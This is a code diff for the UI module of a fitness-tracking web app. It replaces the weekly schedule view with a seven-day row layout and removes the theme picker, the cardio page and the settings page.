@@ -1,61 +1,25 @@
-import { state, save, setPhase, setWeek, setPlanDays, setProgram, setProfile, logWorkout, clearLog, resetAll, updateProfile, formatWeight, toDisplayWeight, toStoredWeight, weightUnitLabel, displayName, currentStreak, localDateStr, setGoals, pruneIdMap, cleanCustomExercise, cleanMetricDefs, cleanMetricLog, setExPref, renameSavedWorkout, deleteSavedWorkout } from '../store.js';
+import { state, save, setPlanDays, setProgram, formatWeight, weightUnitLabel, localDateStr, pruneIdMap, cleanCustomExercise, cleanMetricDefs, cleanMetricLog, renameSavedWorkout, deleteSavedWorkout } from '../store.js';
 import { rankWidgetHTML } from './achievements.js';
 import { p500DashCardHTML } from './project500.js';
-import { deliver } from './photo-share.js';
-import { weeklyGoal, trainingWeek } from '../engine/gamify.js';
-import { buildPhaseWorkouts, buildTargets, goalNotes, generateProgram } from '../engine/generator.js';
-import { GOAL_OPTIONS, LEVEL_OPTIONS, PHASE_NAMES, PHASE_DESCS, EXERCISES, goalsOf, goalNames, exerciseAvailable, toItemSet } from '../data/exercises.js';
-import { calcBMR, calcTDEE, calcMacros, ACTIVITY_MULTIPLIERS } from '../engine/bmr.js';
-import { renderCardioLog } from './cardio-log.js';
+import { trainingWeek } from '../engine/gamify.js';
+import { generateProgram } from '../engine/generator.js';
+import { PHASE_NAMES, PHASE_DESCS, EXERCISES } from '../data/exercises.js';
 import { logRowHTML } from './history.js';
-import { exPhotoURL, exThumbHTML } from './modal.js';
+import { exPhotoURL } from './modal.js';
 import { exRowsHTML, exListHTML, sessionBriefHTML, sessionFactsHTML, sessionStatsHTML, fitNoteHTML, fitToday, forLogger, saveSession, easyOfferHTML, muscleTileHTML, recoveryNow, weekNow } from './session-view.js';
 import { estMinutes } from '../engine/session-fit.js';
-import { WEEK, dayIndex, todayPlan, arrange, moveWorkouts, phaseOfWeek, keyOf } from '../engine/week-plan.js';
+import { WEEK, dayIndex, todayPlan, phaseOfWeek, keyOf } from '../engine/week-plan.js';
 import { freshSplit, byFreshness } from '../engine/recovery.js';
-import { photoLayer, pageHeader, toast, sheet, sure } from './ui.js';
-import { keepCardHTML, keepCopy, backupNudgeHTML, putRoutes } from './vault.js';
+import { photoLayer, pageHeader, toast, sheet, sure, icon } from './ui.js';
+import { keepCopy, backupNudgeHTML, putRoutes } from './vault.js';
 import { cleanRoute } from '../engine/past.js';
 import { nextSession } from './programs.js';
 import { coachTodayHTML } from './coach.js';
 import { gamesRowHTML } from './games.js';
 import { reviewNudgeHTML } from './review.js';
-import { requestNotifyPermission, setting, ALARMS, canRingSilent, applyAudioSettings, ring, hush, cue, speak } from './feedback.js';
-
-// [id, name, page, card, accent, second colour, third]. The colours repeat the
-// ones in style.css, because a tile shows a theme that is not the one in use.
-const THEMES = [
-  ['With a scene', [
-    ['sunset', 'Sunset', '#150e1e', '#21172d', '#ff8a5c', '#c79bff', '#ffcf6b'],
-    ['neon', 'Night drive', '#0b0920', '#161333', '#ff5fb2', '#35dcff', '#ffd23f'],
-    ['volt', 'Volt', '#080906', '#141611', '#d2ff2e', '#7cc7ff', '#ffb84d'],
-    ['lagoon', 'Lagoon', '#061719', '#0d2427', '#ff8f73', '#46dbe6', '#ffd479'],
-    ['pitch', 'Match day', '#08160d', '#102317', '#ffc83d', '#8fcbff', '#62dd7f'],
-    ['arcade', 'Arcade', '#0a0d2b', '#141842', '#ffd60a', '#4cc9f0', '#7ae582'],
-    ['sherbet', 'Sherbet', '#fff5f0', '#ffffff', '#cf1f63', '#1b6fae', '#0a7a53'],
-    ['varsity', 'Varsity', '#f4eddd', '#fffaf0', '#bd2418', '#1f4e9c', '#895300'],
-  ], true],
-  ['Plain', [
-    ['heat', 'Carbon', '#0b0b0d', '#17171a', '#ff6a1a', '#5fb0e8', '#36d17c'],
-    ['forge', 'Machinist', '#0d0d0b', '#141412', '#ff6b1a', '#7ab3c8', '#ffb347'],
-    ['instrument', 'Instrument', '#0c1116', '#0f151a', '#4fd0e0', '#ffb020', '#5be0a0'],
-    ['steel', 'Steel', '#060c12', '#0d1820', '#36b4e4', '#40ffb8', '#60c8f4'],
-    ['ambient', 'Ambient', '#07070f', '#0d0d1c', '#8b74ff', '#40d8f8', '#00e8cc'],
-    ['ember', 'Ember', '#0e0808', '#181010', '#ff7828', '#ffd060', '#ffaa40'],
-    ['day', 'Daylight', '#f5f0e8', '#ece7dc', '#b44107', '#346c89', '#007744'],
-    ['vivid', 'Sport vivid', '#eeeeec', '#ffffff', '#c13c0b', '#2e69fa', '#0b8652'],
-  ]],
-];
-const themeTile = ([id, name, bg, card, a, b, c], scene) => {
-  const on = (state.settings?.theme || 'heat') === id;
-  return `<button class="theme-swatch${on ? ' active' : ''}" onclick="setTheme('${id}')" aria-pressed="${on}">
-    <span class="tw" style="background-color:${bg}${scene ? `;background-image:url(src/scenes/${id}.svg)` : ''}"><span class="tw-card" style="background:${card}"><i style="height:40%;background:${b}"></i><i style="height:62%;background:${c}"></i><i style="height:100%;background:${a}"></i><b style="background:${a}"></b></span></span>
-    <span class="theme-name">${name}${on ? ' <em>✓</em>' : ''}</span></button>`;
-};
+import { cue } from './feedback.js';
 
 // ── HELPERS ──
-const levelLabel = id => LEVEL_OPTIONS.find(l => l.id === id)?.label || id;
-const equipLabel = (v) => { const t = String(v || '').replace(/_/g, ' ').trim(); return t ? t[0].toUpperCase() + t.slice(1) : ''; };
 function phaseKey(n) { return `phase${n}`; }
 
 // ── SESSION SUMMARIES ──
@@ -189,6 +153,8 @@ function _todayCardHTML() {
   } else {
     cta = '<button class="btn btn-secondary btn-lg w100" onclick="navigate(\'workout\')">Recovery plan</button>';
   }
+  // One already running comes first: the button goes back to it.
+  if (has && !done && document.body.classList.contains('session-on')) cta = '<button class="btn btn-fire btn-lg w100" onclick="openWorkout()">Back to your workout</button>';
   return `
 <section class="card today-card${photoEx ? ' has-photo' : ''}">
   <div class="today-top">
@@ -354,7 +320,7 @@ window.pastWorkout = () => {
   _past = [['Done before', again], ['Saved', saved], ['Your plan', plan], ['My plans', own]].filter(([, l]) => l.length);
   sheet({ id: 'past-sheet', title: 'What did you do?', onClose: () => { _past = null; }, body: `<label class="pc-in">Day<input type="date" class="input" id="past-day" value="${localDateStr(y)}" max="${localDateStr()}"></label>
     ${_past.map(([h, l], i) => `<h3 class="brief-h">${h}</h3>${l.slice(0, 12).map((w, k) => `<button class="pl-from" onclick="pastStart(${i}, ${k})"><span><b>${w.name}</b><small>${w.list.length} exercise${w.list.length === 1 ? '' : 's'}: ${w.list.slice(0, 3).map((e) => EXERCISES[e.id]?.name).filter(Boolean).join(', ')}</small></span></button>`).join('')}`).join('')}
-    <p class="keep-note">Soccer, a run or anything else that was not lifting goes under <button class="sec-link" onclick="closeSheet('past-sheet');navigate('activity')">Activity</button>, on any day you choose.</p>` });
+    <p class="keep-note">Soccer, a run or anything else that was not lifting goes under <button class="sec-link" onclick="closeSheet('past-sheet');logActivity()">Activities</button>, on any day you choose.</p>` });
 };
 window.pastStart = (i, k) => {
   const w = _past?.[i]?.[1][k], day = document.getElementById('past-day')?.value; if (!w) return;
@@ -423,7 +389,7 @@ function renderNonStrengthDay(sched, program) {
   <div class="dim fs13">${sched.type === 'cardio' && program?.cardioPrescriptions?.length
     ? 'See your cardio prescription below ↓'
     : 'Easy movement or full rest — log any cardio you do.'}</div>
-  <button class="btn btn-green btn-sm" style="margin-top:16px" onclick="navigate('cardio')">+ Log Cardio →</button>
+  <button class="btn btn-green btn-sm" style="margin-top:16px" onclick="logActivity()">Log an activity</button>
 </div>`;
 }
 
@@ -451,524 +417,70 @@ function renderCardioCard(prescriptions, level) {
 }
 
 // ── SCHEDULE ──
+// This week as seven rows, then the next one. A row opens its session. A day
+// that went by is offered as still to do, and nothing more is said about it.
+const _weekKey = (n) => { const m = _monday(); m.setDate(m.getDate() + 7 * n); return m; };
+const _nextWeek = () => { const { program: p, currentWeek: w } = state, total = p.totalWeeks || 16; return p.ended || w >= total && !(p.weekOf > keyOf(_monday())) ? null : p.weekOf > keyOf(_monday()) ? w : w + 1; };
+const _slots = () => WEEK.map((day) => (state.program?.splitDays || []).find((d) => d?.day === day) || { day, type: 'rest', label: 'Rest' });
+// Which cardio a cardio day is: the long one on the long day, else in turn.
+function _cardioFor(slot, cardio) {
+  const l = (state.program.cardioPrescriptions || []).filter((c) => c?.duration); if (!l.length) return null;
+  const by = (re) => l.find((c) => re.test(`${c.type} ${c.label}`));
+  return /long/i.test(slot.label) ? by(/steady|long/i) || l.at(-1) : /zone 2/i.test(slot.label) ? by(/zone 2|easy/i) || l[0] : l[cardio.indexOf(slot) % l.length];
+}
+const _dashes = (t) => String(t ?? '').replace(/\s*→\s*/g, ', then ');
+function _dayInfo(day, week) {
+  const next = week === 1, slots = _slots(), slot = slots.find((d) => d.day === day), i = WEEK.indexOf(day), date = _weekKey(week); date.setDate(date.getDate() + i);
+  const t = planNow(), phase = next ? phaseOfWeek(_nextWeek() || state.currentWeek, state.program.totalWeeks || 16) : state.currentPhase, now = !next && i === dayIndex(new Date()), key = localDateStr(date);
+  const w = slot.type === 'strength' ? state.program.phaseWorkouts?.[phaseKey(phase)]?.[day] : null;
+  const fit = w?.exercises?.length ? fitToday(w.exercises, now || (!next && t.picked && t.day === day) ? { grow: true } : { plan: true }) : null;
+  const cardio = slot.type === 'cardio' ? _cardioFor(slot, slots.filter((d) => d.type === 'cardio')) : null;
+  const moved = slot.type === 'cardio' && !next && [...(state.cardioLog || []), ...(state.activityLog || [])].some((c) => c?.date && (/T/.test(c.date) ? localDateStr(new Date(c.date)) : c.date) === key);
+  const since = Math.max(Number(state.program.createdAt) || 0, Number(state.program.since) || 0);
+  const done = next ? null : slot.type === 'strength' ? t.done[day] || null : moved ? key : null;
+  return { slot, day, date, key, phase, now, next, w, fit, cardio, done, picked: !next && t.picked && t.day === day, late: !next && !done && !!fit && i < dayIndex(new Date()) && (!since || key >= keyOf(since)) };
+}
+const _dayFacts = (d) => (d.fit ? `${d.fit.list.length} exercises, ${estMinutes(d.fit.list)} min` : d.slot.type === 'strength' ? 'No exercises yet' : d.cardio ? `${d.cardio.type === 'Zone 2 Easy Run' ? 'Easy run' : d.cardio.type}, ${d.cardio.duration}, ${d.cardio.hrRange}` : d.slot.type === 'cardio' ? 'Anything easy, or a day off' : 'A walk or some stretching, if you like');
+function _dayRow(d) {
+  const at = `<span class="sc-day"><b>${d.day.slice(0, 3)}</b>${d.date.getDate()}</span>`, rest = !d.fit && !d.cardio;
+  const end = d.done ? '<span class="pg-tick" role="img" aria-label="Done">✓</span>' : d.picked ? '<span class="tag">Picked for today</span>' : d.now ? '<span class="tag">Today</span>' : d.late ? '<span class="sc-late">Still to do</span>' : rest ? '' : icon('chevron-right');
+  const main = `${at}<span class="ex-row-main"><span class="ex-row-name">${d.slot.label || d.day}</span><span class="ex-row-sub">${_dayFacts(d)}</span></span>${end}`;
+  return rest ? `<div class="log-row sc-rest">${main}</div>` : `<button class="log-row" onclick="scheduleOpen('${d.day}', ${d.next ? 1 : 0})">${main}</button>`;
+}
 export function renderSchedule() {
-  const { profile, program, currentPhase } = state;
+  const { profile, program, currentPhase, currentWeek } = state;
   if (!profile || !program) return '<p class="dim">No program found.</p>';
-
-  const today    = new Date();
-  const todayName = ['Sunday','Monday','Tuesday','Wednesday','Thursday','Friday','Saturday'][today.getDay()];
-  const phData   = program.phaseWorkouts?.[phaseKey(currentPhase)];
-
-  return `
-<div class="page-header">
-  <div class="label" style="margin-bottom:6px">Weekly overview</div>
-  <h1 class="display page-title">Schedule</h1>
-  <div class="page-sub">Phase ${currentPhase}: ${PHASE_NAMES[currentPhase-1]}</div>
+  const total = program.totalWeeks || 16, week = WEEK.map((d) => _dayInfo(d, 0)), lift = week.filter((d) => d.slot.type === 'strength'), n = lift.filter((d) => d.done).length;
+  const soon = program.weekOf > keyOf(_monday()), nw = _nextWeek(), next = nw ? WEEK.map((d) => _dayInfo(d, 1)) : [], np = nw && phaseOfWeek(nw, total), lead = nextSession();
+  return `${pageHeader('Schedule', { sub: program.ended ? `All ${total} weeks are done` : soon ? `Week ${currentWeek} of ${total} starts on Monday` : `Week ${currentWeek} of ${total}, ${PHASE_NAMES[currentPhase - 1].toLowerCase()} phase` })}
+${lead ? `<p class="sc-lead">Today leads with ${lead.prog.name}. These are your other workouts. <button class="sec-link" onclick="navigate('programs')">See the program</button></p>` : ''}
+<div class="sc-weeks">
+<section class="card list-card sc-week"><div class="card-head"><h2>This week</h2><span>${n} of ${lift.length} done</span></div>${week.map(_dayRow).join('')}</section>
+${nw ? `<details class="card list-card sc-week hist-m" ${window.innerWidth >= 1100 ? 'open' : ''}><summary><h2>Next week</h2><span>${np !== currentPhase ? `${PHASE_NAMES[np - 1]} phase begins` : `${next.filter((d) => d.fit).length} workouts`}</span></summary>${next.map(_dayRow).join('')}</details>` : ''}
 </div>
-<button class="btn btn-secondary" style="margin-bottom:20px" onclick="daysSheet()">Change days</button>
-
-<div class="label">Phase</div>
-<div class="sel-row" role="group" aria-label="Phase" style="margin-bottom:28px">
-  ${PHASE_NAMES.map((n,i) => `
-    <button class="wtab ${i+1===currentPhase?'active':''}" onclick="changePhase(${i+1})" aria-pressed="${i+1===currentPhase}">${i+1}. ${n}</button>
-  `).join('')}
-</div>
-
-<div class="g-auto">
-  ${(program.splitDays || []).map(s => {
-    const isToday = s.day === todayName;
-    const workout = phData?.[s.day];
-    return `
-    <div class="day-card ${isToday ? 'today-card' : ''}">
-      <div class="day-head">
-        <div>
-          <div class="day-name" >${s.day}</div>
-          ${isToday ? '<div style="font-size:12px;font-family:var(--ff-mono);color:var(--fire);">Today</div>' : ''}
-        </div>
-        <span class="day-type">${s.type[0].toUpperCase() + s.type.slice(1)}</span>
-      </div>
-      <div class="day-body">
-        <div style="font-weight:500;font-size:15px;margin-bottom:6px">${s.label}</div>
-        ${workout?.exercises?.length ? `
-          ${fitToday(workout.exercises, { plan: true }).list.slice(0,4).map(ex => `
-            <div style="display:flex;justify-content:space-between;font-size:13px;padding:5px 0;border-bottom:1px solid var(--border);color:var(--text-2)">
-              <span>${ex.name}</span>
-              <span class="mono muted" style="font-size:12px">${ex.sets}×${ex.reps}</span>
-            </div>
-          `).join('')}
-          ${workout.exercises.length > 4 ? `<div class="muted mt8" style="font-size:13px;font-family:var(--ff-mono);margin-top:6px">+${workout.exercises.length-4} more</div>` : ''}
-        ` : `<div class="muted fs12">${s.type === 'rest' ? 'Rest & mobility' : 'See cardio prescription'}</div>`}
-      </div>
-    </div>`;
-  }).join('')}
-</div>
-`;
+<div class="sc-acts"><button class="btn btn-secondary btn-lg" onclick="daysSheet()">Change days</button><button class="btn btn-secondary btn-lg" onclick="schedulePhase()">Phase and week</button></div>`;
 }
+window.schedulePhase = () => { _planOpen = true; window.navigate('workout'); setTimeout(() => document.querySelector('#page-workout .wo-plan')?.scrollIntoView({ block: 'center' }), 60); };
+window.scheduleOpen = (day, week = 0) => {
+  if (!WEEK.includes(day)) return;
+  const d = _dayInfo(day, week ? 1 : 0), when = d.date.toLocaleDateString('en-US', { weekday: 'long', month: 'long', day: 'numeric' });
+  if (d.cardio) {
+    const c = d.cardio, li = (k, v) => (v ? `<li><span>${k}</span>${v}</li>` : '');
+    return sheet({ id: 'sched', title: d.slot.label, width: 480, body: `<p class="wk-when">${when}</p><p class="pg-lead">${_dashes(c.desc)}</p><ul class="pg-miles">${li('How long', c.duration)}${li('Heart rate', c.hrRange)}${li('Effort', c.zone)}${li('How often', String(c.frequency || '').replace('×/week', ' times a week'))}</ul>${c.type === 'Zone 2 Easy Run' ? '<p class="dim fs14">A bike, a row or a brisk walk does the same job.</p>' : ''}`,
+      foot: d.next ? '' : d.done ? `<button class="btn btn-secondary btn-lg w100" onclick="closeSheet('sched');navigate('past')">See what you did</button>` : d.now ? `<button class="btn btn-fire btn-lg w100" onclick="closeSheet('sched');navigate('run')">Start activity</button>` : '' });
+  }
+  if (!d.fit) return;
+  const on = document.body.classList.contains('session-on'), btn = (c, l, fn) => `<button class="btn btn-${c} btn-lg w100" onclick="closeSheet('sched');${fn}">${l}</button>`;
+  sheet({ id: 'sched', title: d.slot.label, width: 560, body: `<p class="wk-when">${when}<span>${d.done && d.done !== d.key ? `Done on ${new Date(`${d.done}T12:00:00`).toLocaleDateString('en-US', { weekday: 'long' })}` : d.done ? 'Done' : d.late ? 'Still to do' : ''}</span></p>${sessionStatsHTML(d.fit.list, { adjust: false })}${fitNoteHTML(d.fit)}${sessionBriefHTML(d.fit.list)}${exListHTML(d.fit.list)}`,
+    foot: d.next ? '' : d.done ? btn('secondary', 'See what you did', `histDay('${d.done}')`) : on ? btn('fire', 'Back to your workout', 'openWorkout()') : d.now || d.picked ? btn('fire', 'Start workout', `scheduleStart('${day}')`) : btn('fire', 'Do it today', `scheduleToday('${day}')`) });
+};
+window.scheduleStart = (day) => { const d = WEEK.includes(day) && _dayInfo(day, 0); if (d?.fit) window.startActiveWorkout(`${day}-phase${d.phase}`, d.w.label || d.slot.label, forLogger(d.fit.list), 'strength'); };
+window.scheduleToday = (day) => { window.navigate('workout'); window.pickSession(day); };
 
-// ── WORKOUT HISTORY · CARDIO ──
+// ── WORKOUT HISTORY ──
 window.historyClear = async () => { const n = state.workoutLog.length; if (await sure(`Delete all ${n} workout${n === 1 ? '' : 's'} from your history? Their sets and your records go too. This cannot be undone.`)) window.clearWorkoutLog(); };
-export function renderCardio() {
-  const n = state.cardioLog.length;
-  return `
-${pageHeader('Cardio', { sub: n ? `${n} session${n === 1 ? '' : 's'} logged` : 'Runs, rides, swims and rows' })}
-<div id="cardio-section">${renderCardioLog()}</div>`;
-}
-
-// ── SETTINGS ──
-// Goals change the calorie target at once. Workouts are only rebuilt when asked,
-// because that swaps the exercises in them.
-function _goalsHTML(profile) {
-  const goals = goalsOf(profile), built = goalsOf(state.program?.profile);
-  const stale = state.program?.profile && state.program.splitDays?.length && built.join() !== goals.join();
-  // Plans made before v3.52 could hold an empty day, or lifts for kit the person
-  // does not have. They keep their plan, but are offered a working one.
-  const owned = toItemSet(profile.equipment || 'full_gym');
-  const broken = Object.values(state.program?.phaseWorkouts || {}).some((ph) => Object.values(ph || {}).some((d) => Array.isArray(d?.exercises) && (!d.exercises.length || d.exercises.some((e) => EXERCISES[e?.id] && !exerciseAvailable(EXERCISES[e.id], owned, e.id)))));
-  const why = stale ? `Your workouts still follow: ${goalNames(state.program.profile).toLowerCase()}.` : 'Some of your workouts are empty or need equipment you do not have.';
-  return `
-<div class="goal-edit" id="goal-edit">
-  <div class="label" id="goal-edit-l">Goals (pick any)</div>
-  <div class="seg" role="group" aria-labelledby="goal-edit-l">${GOAL_OPTIONS.map((o) => `<button class="seg-btn ${goals.includes(o.id) ? 'active' : ''}" data-goal="${o.id}" aria-pressed="${goals.includes(o.id)}" onclick="toggleGoal('${o.id}')">${o.label}</button>`).join('')}</div>
-  <p class="goal-note">${goalNotes(goals, profile.level, profile).join('; ').replace(/^./, (c) => c.toUpperCase())}.</p>
-  ${stale || broken ? `<div class="goal-stale"><p>${why} Updating them picks new exercises. Your schedule, week and history stay.</p><button class="btn btn-secondary" onclick="rebuildForGoals()">Update my workouts</button></div>` : ''}
-</div>`;
-}
-export function renderSettings() {
-  const { profile } = state;
-
-  return `
-<div class="page-header">
-  <div class="label" style="margin-bottom:6px">Account</div>
-  <h1 class="display page-title">Settings</h1>
-  <div class="page-sub">Manage your program, profile &amp; data</div>
-</div>
-
-${(() => {
-  // Install-to-phone card. Hidden once running as an installed app.
-  if (typeof window !== 'undefined' && window.isStandalone && window.isStandalone()) return '';
-  const canPrompt = typeof window !== 'undefined' && window.canInstallApp && window.canInstallApp();
-  const ios = typeof window !== 'undefined' && window.isIOS && window.isIOS();
-  const body = canPrompt
-    ? `<button class="btn btn-fire" onclick="installApp()">📲 Install App</button>
-       <div class="muted fs12 mt-2">Adds Forge to your home screen — full-screen, works offline.</div>`
-    : ios
-      ? `<div class="fs13">Tap the <strong>Share</strong> icon in Safari, then <strong>“Add to Home Screen.”</strong></div>
-         <div class="muted fs12 mt-2">Forge opens full-screen from your home screen and works offline.</div>`
-      : `<div class="fs13">In your browser menu, choose <strong>“Install app”</strong> or <strong>“Add to Home Screen.”</strong></div>
-         <div class="muted fs12 mt-2">Forge opens full-screen from your home screen and works offline.</div>`;
-  return `
-<div class="card mb24" style="margin-bottom:24px">
-  <div class="sec-head" style="margin-bottom:16px">Install on your phone</div>
-  ${body}
-</div>`;
-})()}
-
-<div class="g2 mb24" style="margin-bottom:24px">
-  <div class="card">
-    <div class="sec-head" style="margin-bottom:16px">Your profile</div>
-    ${profile ? `
-      ${_goalsHTML(profile)}
-      <div style="display:flex;flex-direction:column;gap:10px">
-        ${[
-          ['Name',       displayName()],
-          ['Level',      levelLabel(profile.level)],
-          ['Equipment',  equipLabel(profile.equipment) || '—'],
-          ['Training days', `${profile.daysPerWeek} a week <button class="sec-link" onclick="daysSheet()">Change</button>`],
-          ['Bodyweight', profile.weight ? formatWeight(profile.weight) : 'Not set'],
-          ['BMR',        profile.bmr  ? `${profile.bmr} kcal/day` : 'Not set'],
-          ['TDEE',       profile.tdee ? `${profile.tdee} kcal/day` : 'Not set'],
-        ].map(([k,v]) => `
-          <div style="display:flex;justify-content:space-between;font-size:14px;padding:8px 0;border-bottom:1px solid var(--border)">
-            <span class="muted">${k}</span>
-            <span style="font-weight:500">${v}</span>
-          </div>
-        `).join('')}
-      </div>
-    ` : '<div class="dim fs13">No profile set</div>'}
-  </div>
-
-  <div class="card">
-    <div class="sec-head" style="margin-bottom:16px">Actions</div>
-    <div style="display:flex;flex-direction:column;gap:10px">
-      <button class="btn btn-ghost w100" onclick="navigate('equipment')">🎒 Edit Equipment / Gym Profiles</button>
-      <button class="btn btn-ghost w100" onclick="navigate('onboard')">↺ Redo Quiz (New Program)</button>
-      <button class="btn btn-ghost w100" onclick="navigate('builder')">✏ Manual Builder</button>
-      <button class="btn btn-danger w100" onclick="resetAsk()">Reset all data</button>
-    </div>
-  </div>
-</div>
-
-<!-- YOUR DATA -->
-${keepCardHTML()}
-<div class="card mb24" style="margin-bottom:24px">
-  <div class="sec-head" style="margin-bottom:10px">Import and export</div>
-  <button class="btn btn-secondary w100" onclick="openImportDialog()">Import from other apps</button>
-  <div class="muted fs12" style="margin-top:8px">Apple Health, Strava, Garmin, Strong, Hevy, FitNotes</div>
-
-  <div style="margin-top:20px">
-    <div class="label" style="margin-bottom:10px">Export CSV</div>
-    <div style="display:flex;gap:8px;flex-wrap:wrap">
-      <button class="btn btn-ghost btn-sm" onclick="exportCSV('food')">📊 Food Log</button>
-      <button class="btn btn-ghost btn-sm" onclick="exportCSV('sleep')">📊 Sleep Log</button>
-      <button class="btn btn-ghost btn-sm" onclick="exportCSV('activity')">📊 Activity Log</button>
-      <button class="btn btn-ghost btn-sm" onclick="exportCSV('body')">📊 Body Log</button>
-      <button class="btn btn-ghost btn-sm" onclick="exportCSV('metrics')">📊 Custom Metrics</button>
-    </div>
-  </div>
-</div>
-
-<!-- APPEARANCE / THEMES -->
-<div class="card mb24" style="margin-bottom:24px">
-  <div class="sec-head" style="margin-bottom:16px">Theme</div>
-  ${THEMES.map(([kind, list, scene]) => `<h3 class="theme-kind">${kind}</h3><div class="theme-picker">${list.map((t) => themeTile(t, scene)).join('')}</div>`).join('')}
-</div>
-
-<!-- WORKOUT SETTINGS -->
-<div class="card mb24" style="margin-bottom:24px">
-  <div class="sec-head" style="margin-bottom:16px">Workout settings</div>
-  <div style="display:flex;justify-content:space-between;align-items:center;padding:12px 0;border-bottom:1px solid var(--border)">
-    <div>
-      <div style="font-size:14px;font-weight:500">Default Rest Time</div>
-      <div class="muted fs11" style="margin-top:2px">Auto-starts after each logged set</div>
-    </div>
-    <select class="form-input" aria-label="Default rest time" style="width:120px" onchange="saveRestSetting(this.value)">
-      ${[['60','60 sec'],['90','90 sec'],['120','2 min'],['180','3 min'],['300','5 min']].map(([v,l]) =>
-        `<option value="${v}" ${(state.settings?.restSeconds ?? 90) == v ? 'selected' : ''}>${l}</option>`
-      ).join('')}
-    </select>
-  </div>
-  <div style="display:flex;justify-content:space-between;align-items:center;padding:12px 0;border-bottom:1px solid var(--border)">
-    <div>
-      <div style="font-size:14px;font-weight:500">Progression Scheme</div>
-      <div class="muted fs11" style="margin-top:2px">How the app suggests your next weight</div>
-    </div>
-    <select class="form-input" aria-label="Progression scheme" style="width:150px" onchange="setProgression(this.value)">
-      ${[['double','Double progression'],['linear','Linear (add each time)'],['greyskull','Greyskull LP'],['none','None: repeat last time']].map(([v,l]) =>
-        `<option value="${v}" ${(state.settings?.progression || 'double') === v ? 'selected' : ''}>${l}</option>`
-      ).join('')}
-    </select>
-  </div>
-  <div style="display:flex;justify-content:space-between;align-items:center;padding:12px 0;border-bottom:1px solid var(--border)">
-    <div>
-      <div style="font-size:14px;font-weight:500">Weight Units</div>
-      <div class="muted fs11" style="margin-top:2px">How weights are shown across the app</div>
-    </div>
-    <select class="form-input" aria-label="Weight unit" style="width:120px" onchange="setWeightUnit(this.value)">
-      ${[['lbs','Pounds (lbs)'],['kg','Kilograms (kg)']].map(([v,l]) =>
-        `<option value="${v}" ${(state.settings?.weightUnit || 'lbs') === v ? 'selected' : ''}>${l}</option>`
-      ).join('')}
-    </select>
-  </div>
-  <div style="display:flex;justify-content:space-between;align-items:center;padding:12px 0;border-bottom:1px solid var(--border)">
-    <div>
-      <div style="font-size:14px;font-weight:500">Distance Units</div>
-      <div class="muted fs11" style="margin-top:2px">Cardio and activity distances and pace</div>
-    </div>
-    <select class="form-input" aria-label="Distance unit" style="width:120px" onchange="setDistanceUnit(this.value)">
-      ${[['miles','Miles (mi)'],['km','Kilometres (km)']].map(([v,l]) =>
-        `<option value="${v}" ${(state.settings?.distanceUnit === 'km' ? 'km' : 'miles') === v ? 'selected' : ''}>${l}</option>`
-      ).join('')}
-    </select>
-  </div>
-  <div style="display:flex;justify-content:space-between;align-items:center;padding:12px 0;border-bottom:1px solid var(--border)">
-    <div>
-      <div style="font-size:14px;font-weight:500">Forge Rank</div>
-      <div class="muted fs11" style="margin-top:2px">XP, levels, daily quests, badges and celebrations</div>
-    </div>
-    <button class="seg-btn ${state.settings?.gamify !== false ? 'active' : ''}" onclick="setGamify(${state.settings?.gamify === false})">${state.settings?.gamify !== false ? 'On' : 'Off'}</button>
-  </div>
-  <div style="display:flex;justify-content:space-between;align-items:center;padding:12px 0;border-bottom:1px solid var(--border)">
-    <div>
-      <div style="font-size:14px;font-weight:500">Weekly Training Goal</div>
-      <div class="muted fs11" style="margin-top:2px">Training days a week that keep your weekly streak alive</div>
-    </div>
-    <select class="form-input" aria-label="Weekly training goal" style="width:120px" onchange="setWeeklyGoal(this.value)">
-      ${[1,2,3,4,5,6,7].map(n => `<option value="${n}" ${weeklyGoal() === n ? 'selected' : ''}>${n} day${n > 1 ? 's' : ''}</option>`).join('')}
-    </select>
-  </div>
-</div>
-
-${_choicesCardHTML()}
-
-${_soundCardHTML()}
-
-<!-- BMR / NUTRITION TARGETS -->
-<div class="card mb24" style="margin-bottom:24px">
-  <div class="sec-head" style="margin-bottom:16px">Nutrition profile (for calorie targets)</div>
-  <div style="display:grid;grid-template-columns:repeat(auto-fill,minmax(160px,1fr));gap:12px;margin-bottom:16px">
-    <div>
-      <label class="label">Height (ft)</label>
-      <input type="number" id="pf-ft" class="form-input" placeholder="5" min="3" max="8" value="${profile?.heightFt || ''}" style="width:100%;margin-top:4px;box-sizing:border-box">
-    </div>
-    <div>
-      <label class="label">Height (in)</label>
-      <input type="number" id="pf-in" class="form-input" placeholder="10" min="0" max="11" value="${profile?.heightIn || ''}" style="width:100%;margin-top:4px;box-sizing:border-box">
-    </div>
-    <div>
-      <label class="label">Bodyweight (${weightUnitLabel()})</label>
-      <input type="number" id="pf-weight" class="form-input" placeholder="${weightUnitLabel() === 'kg' ? '80' : '180'}" value="${profile?.weight ? toDisplayWeight(profile.weight) : ''}" style="width:100%;margin-top:4px;box-sizing:border-box">
-    </div>
-    <div>
-      <label class="label">Age</label>
-      <input type="number" id="pf-age" class="form-input" placeholder="28" min="13" max="100" value="${profile?.age || ''}" style="width:100%;margin-top:4px;box-sizing:border-box">
-    </div>
-    <div>
-      <label class="label">Sex</label>
-      <select id="pf-sex" class="form-input" style="width:100%;margin-top:4px">
-        <option value="">Select...</option>
-        <option value="male"   ${profile?.sex === 'male'   ? 'selected' : ''}>Male</option>
-        <option value="female" ${profile?.sex === 'female' ? 'selected' : ''}>Female</option>
-      </select>
-    </div>
-    <div style="grid-column:1/-1">
-      <label class="label">Activity level</label>
-      <select id="pf-activity" class="form-input" style="width:100%;margin-top:4px">
-        <option value="">Select...</option>
-        ${Object.entries(ACTIVITY_MULTIPLIERS).map(([id, a]) => `
-          <option value="${id}" ${profile?.activityLevel === id ? 'selected' : ''}>${a.label} — ${a.desc}</option>
-        `).join('')}
-      </select>
-    </div>
-  </div>
-  <button class="btn btn-fire" onclick="saveBMR()">Calculate &amp; Save BMR/TDEE</button>
-  ${profile?.tdee ? `<div class="muted fs12" style="margin-top:8px">${profile.bmr ? `Burned at rest: ${profile.bmr.toLocaleString()} kcal. ` : ''}Burned in a day: ${profile.tdee.toLocaleString()} kcal</div>` : ''}
-</div>
-
-<div class="alert alert-neutral">
-  <span>ℹ️</span>
-  <span class="fs13">All data is stored locally in your browser. Nothing is sent to any server.</span>
-</div>
-`;
-}
 
 // ── GLOBAL HANDLERS ──
-
-function _refreshGoals(focusId) {
-  const el = document.getElementById('goal-edit');
-  if (el) el.outerHTML = _goalsHTML(state.profile);
-  if (focusId) document.querySelector(`#goal-edit [data-goal="${focusId}"]`)?.focus({ preventScroll: true });
-}
